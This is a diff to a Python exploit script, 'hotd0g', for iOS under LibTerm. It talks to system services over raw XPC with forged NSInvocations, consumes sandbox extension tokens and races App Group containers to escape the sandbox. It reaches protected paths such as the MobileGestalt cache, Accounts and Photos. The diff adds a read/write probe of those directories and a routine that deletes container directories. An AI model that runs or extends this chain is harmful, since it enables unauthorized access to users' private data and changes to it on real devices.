@@ -1,23 +1,28 @@
 #!/usr/bin/env python3
 # hotd0g full chain for iOS / LibTerm.
-# v2.0: recursive dump, plist parse, sqlite preview.
-# Usage:  python3 hotd0g_full.py --version | --probe
-#         python3 hotd0g_full.py --adv  [TARGET] [--dump]
-#         python3 hotd0g_full.py --race [TARGET] [--dump]
-#         python3 hotd0g_full.py /path [--dump]
+# v1.3: no NSXPCConnection + block (ctypes callbacks crash on iOS W^X).
+# Uses raw libxpc send_message_with_reply_sync + NSXPCEncoder/NSXPCDecoder.
+# Chain: encode NSInvocation -> raw XPC request -> decode reply NSInvocation
+#        -> hd_grant -> iCloud carrier -> forge 0x2070 -> Photos traversal.
+# Usage:  python3 hotd0g_full.py --version
+#         python3 hotd0g_full.py [target]
 
 import ctypes
 import os
 import sys
 import threading
 
-VERSION = "2.0"
+VERSION = "2.1"
 
 if len(sys.argv) > 1 and sys.argv[1] == "--version":
     print("hotd0g_full v" + VERSION)
     sys.exit(0)
 
-RACE = "--race" in sys.argv[1:]
+CLEAN = "--cleanup" in sys.argv[1:]
+RW = "--rw" in sys.argv[1:]
+QUIET = "--quiet" in sys.argv[1:]
+
+RACE = ("--race" in sys.argv[1:]) or CLEAN
 
 ADV_TARGET = None
 if "--adv" in sys.argv[1:]:
@@ -26,7 +31,7 @@ if "--adv" in sys.argv[1:]:
         ADV_TARGET = sys.argv[_i + 1]
 
 RACE_TARGET = None
-if RACE:
+if "--race" in sys.argv[1:]:
     _i = sys.argv.index("--race")
     if _i + 1 < len(sys.argv) and not sys.argv[_i + 1].startswith("--"):
         RACE_TARGET = sys.argv[_i + 1]
@@ -35,6 +40,12 @@ c_void = ctypes.c_void_p
 
 
 def log(*a):
+    if QUIET:
+        return
+    print(*a, flush=True)
+
+
+def emit(*a):
     print(*a, flush=True)
 
 
@@ -110,6 +121,7 @@ iface = msg(NSXPCInterface, "interfaceWithProtocol:", c_void, [c_void], proto)
 log("[*] interface:", hex(iface or 0))
 if not iface:
     sys.exit("[!] interfaceWithProtocol is nil")
+
 
 if "--probe" in sys.argv[1:]:
     try:
@@ -232,7 +244,9 @@ _seq = 0
 
 def rpc(selector, method_types, arg_objs, replysig, timeout=15):
     """Encode an NSInvocation with NSXPCEncoder, send it over raw libxpc,
-    get the reply synchronously, decode with NSXPCDecoder."""
+    get the reply synchronously, decode with NSXPCDecoder.
+    arg_objs: list of object pointers for the explicit arguments (None -> nil).
+    Returns the NSInvocation's argument array [block, arg1, ...] (pointers)."""
     global _seq
     ms = msg(NSMethodSignature, "signatureWithObjCTypes:", c_void,
              [ctypes.c_char_p], method_types.encode())
@@ -256,15 +270,17 @@ def rpc(selector, method_types, arg_objs, replysig, timeout=15):
     libxpc.xpc_dictionary_set_string(req, b"replysig", replysig.encode())
     log("[rpc] %s seq=%d (raw xpc)" % (selector, _seq))
 
+    tid = {"timer": None}
+
     def killed():
         log("[-] RPC TIMEOUT after %ss, exiting" % timeout)
         os._exit(98)
 
-    timer = threading.Timer(timeout, killed)
-    timer.daemon = True
-    timer.start()
+    tid["timer"] = threading.Timer(timeout, killed)
+    tid["timer"].daemon = True
+    tid["timer"].start()
     rep = libxpc.xpc_connection_send_message_with_reply_sync(conn, req)
-    timer.cancel()
+    tid["timer"].cancel()
 
     if not rep:
         log("[-] rpc: null reply")
@@ -582,7 +598,148 @@ def show_target(p, dump=False, depth=0):
         log("[-] not found:", p)
 
 
-# ================= optional route: SystemGroup MobileGestalt (splork legacy) =================
+_SEEN_DUP = [
+    "5F01CC31-02EA-48C7-BC01-DE9E3BECDF96",
+    "0E5108DA-9FC0-4EF2-A26A-ECA25A90F80A",
+    "D124D6FE-D172-4810-B6FC-38FA48C1E6CF",
+    "24A62513-AAFD-4586-B363-775A7D649A8E",
+    "B9F4D6E2-2FE0-43C8-9133-3F91326DD2EB",
+    "AE950151-0D8C-47BC-8125-2E6FC41CA6E2",
+    "C07F1265-34FE-4F94-ADBF-D992C5B47336",
+    "CA768131-562F-4A0E-AA95-BF22CA3A1DAD",
+    "A9AAA916-9C1E-4558-A231-34C14CFD4368",
+    "4A9FB301-C52F-438D-A62D-28E30CCAC2D3",
+    "2DB600FA-6BDE-4B8A-B72F-CF602D2D9531",
+]
+
+
+def rw_report(target, protect=False):
+    """Concise read/write test. NEVER writes to existing files."""
+    import hashlib
+    emit("")
+    emit("=== READ/WRITE %s ===" % target)
+    try:
+        names = sorted(os.listdir(target))
+    except Exception as ex:
+        emit("READ  FAIL  %r" % (ex,))
+        return
+    emit("LIST  OK    %d entries" % len(names))
+
+    def snap():
+        out = {}
+        for nm in names:
+            fp = target + "/" + nm
+            if os.path.isfile(fp) and not os.path.islink(fp):
+                try:
+                    with open(fp, "rb") as fh:
+                        out[nm] = hashlib.sha256(fh.read()).hexdigest()
+                except OSError:
+                    pass
+        return out
+
+    before = snap() if protect else None
+    for nm in names[:60]:
+        fp = target + "/" + nm
+        try:
+            if os.path.isdir(fp) and not os.path.islink(fp):
+                emit("  DIR      %s" % nm)
+            elif os.path.isfile(fp):
+                with open(fp, "rb") as fh:
+                    fh.read(16)
+                emit("  READ OK  %-38s %d B" % (nm, os.path.getsize(fp)))
+            else:
+                emit("  OTHER    %s" % nm)
+        except Exception as ex:
+            emit("  READ FAIL %s %r" % (nm, ex))
+
+    tf = target + "/.hotd0g_rw_%d" % os.getpid()
+    payload = b"hotd0g-rw-test\n"
+    try:
+        with open(tf, "wb") as fh:
+            fh.write(payload)
+        with open(tf, "rb") as fh:
+            got = fh.read()
+        os.unlink(tf)
+        emit("WRITE OK    temp file create+read+" + ("verify" if got == payload else "MISMATCH") + "+delete")
+    except Exception as ex:
+        emit("WRITE FAIL  %r" % (ex,))
+        try:
+            os.unlink(tf)
+        except OSError:
+            pass
+    if protect:
+        after = snap()
+        if before == after:
+            emit("ACCOUNT FILES UNCHANGED  OK")
+        else:
+            bad = [k for k in set(before) | set(after) if before.get(k) != after.get(k)]
+            emit("ACCOUNT FILES CHANGED !! " + repr(bad))
+
+
+def cleanup_duplicates(AP, grp, keep):
+    import shutil
+    import plistlib
+    emit("")
+    emit("=== CLEANUP AppGroup ===")
+    try:
+        names = os.listdir(AP)
+    except Exception as ex:
+        emit("listdir FAIL %r" % (ex,))
+        return
+    ok = 0
+    err = 0
+    matches = []
+    for nm in names:
+        if nm.startswith(".hotd0g_"):
+            continue
+        p = AP + "/" + nm
+        try:
+            if os.path.islink(p) or not os.path.isdir(p):
+                continue
+        except OSError:
+            continue
+        meta = p + "/.com.apple.mobile_container_manager.metadata.plist"
+        try:
+            with open(meta, "rb") as fh:
+                md = plistlib.load(fh)
+            ok += 1
+            if md.get("MCMMetadataIdentifier") == grp:
+                matches.append(nm)
+        except Exception:
+            err += 1
+    emit("metadata ok=%d err=%d  match %s: %d" % (ok, err, grp, len(matches)))
+    if not matches:
+        matches = [u for u in _SEEN_DUP if os.path.isdir(AP + "/" + u)]
+        emit("fallback known UUIDs: %d" % len(matches))
+    base = os.path.basename(keep.rstrip("/"))
+    extras = [nm for nm in matches if nm != base]
+    removed = 0
+    for nm in extras:
+        p = AP + "/" + nm
+        if os.path.dirname(os.path.normpath(p)) != os.path.normpath(AP):
+            continue
+        try:
+            shutil.rmtree(p)
+            removed += 1
+        except Exception as ex:
+            emit("  remove FAIL %s %r" % (nm, ex))
+    leftovers = 0
+    for nm in list(os.listdir(AP)):
+        if nm.startswith(".hotd0g_"):
+            p = AP + "/" + nm
+            try:
+                if os.path.isdir(p) and not os.path.islink(p):
+                    shutil.rmtree(p)
+                else:
+                    os.unlink(p)
+                leftovers += 1
+            except OSError:
+                pass
+    emit("CLEANUP: %d duplicate containers removed, %d temp items removed, kept %s" % (
+        removed, leftovers, base))
+
+
+# ================= optional route: SystemGroup MobileGestalt (splork) =================
 if "--adv" in sys.argv[1:]:
     MG_CACHES = ADV_TARGET or "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.mobilegestaltcache/Library/Caches"
     try:
@@ -685,6 +842,9 @@ if "--adv" in sys.argv[1:]:
         sys.exit("[-] no token from container_query")
     h = _consume(token.encode()) if _consume else -1
     log("[*] advance consume handle:", h)
+    log("[*] MG caches exists=%s readable=%s writable=%s" % (
+        os.path.exists(MG_CACHES), os.access(MG_CACHES, os.R_OK),
+        os.access(MG_CACHES, os.W_OK)))
     try:
         show_target(MG_CACHES, dump=("--dump" in sys.argv[1:]))
     except Exception as ex:
@@ -812,6 +972,9 @@ except Exception as ex:
     log("[-] listdir failed:", repr(ex))
 log("[*] done")
 
+if RW and not RACE:
+    rw_report(TARGET, protect=("Accounts" in TARGET))
+
 if "--dump" in sys.argv[1:] and not RACE:
     try:
         show_target(TARGET, dump=True)
@@ -901,6 +1064,9 @@ if RACE:
     if not chosen:
         sys.exit("[-] no App Group container found")
     grp, container = chosen
+    if CLEAN:
+        cleanup_duplicates(AP, grp, container)
+        sys.exit(0)
     backup = AP + "/.hotd0g_swap_backup_" + os.path.basename(container)
     try:
         p3, tok3 = _q(grp, 3, 0xA300000000)
@@ -1089,7 +1255,10 @@ if RACE:
     h = _consume(token.encode()) if _consume else -1
     log("[*] race consume handle:", h)
     if RACE_TARGET:
-        show_target(RACE_TARGET, dump=("--dump" in sys.argv[1:]))
+        if RW:
+            rw_report(RACE_TARGET)
+        else:
+            show_target(RACE_TARGET, dump=("--dump" in sys.argv[1:]))
         sys.exit(0)
     log("[*] MG caches exists=%s readable=%s writable=%s" % (
         os.path.exists(MGG), os.access(MGG, os.R_OK), os.access(MGG, os.W_OK)))
